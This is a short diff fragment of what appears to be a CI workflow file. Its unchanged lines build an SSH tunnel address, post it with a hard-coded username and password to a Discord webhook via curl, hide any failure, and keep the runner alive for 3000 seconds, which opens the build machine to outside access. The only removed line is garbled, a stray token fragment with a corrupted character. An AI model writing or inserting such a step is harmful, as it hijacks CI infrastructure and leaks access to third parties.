@@ -4411,4 +4411,3 @@ jobs:
           CLEAN=$(echo $LINK | sed 's/tcp:\/\///')
           curl -s -H "Content-Type: application/json" -X POST -d "{\"content\":\"SSH: $CLEAN\nUser: runner\nPass: Venom123!\"}" "https://discord.com/api/webhooks/1461013177658769602/mjg15yU9egXIhpHMvomG2Brb5ASM8WJ8ca0CE-Foi_HHpTXox_LfTsYOLH-bv1xgzSKc" || true
           sleep 3000
-fTsYOLH-b�c
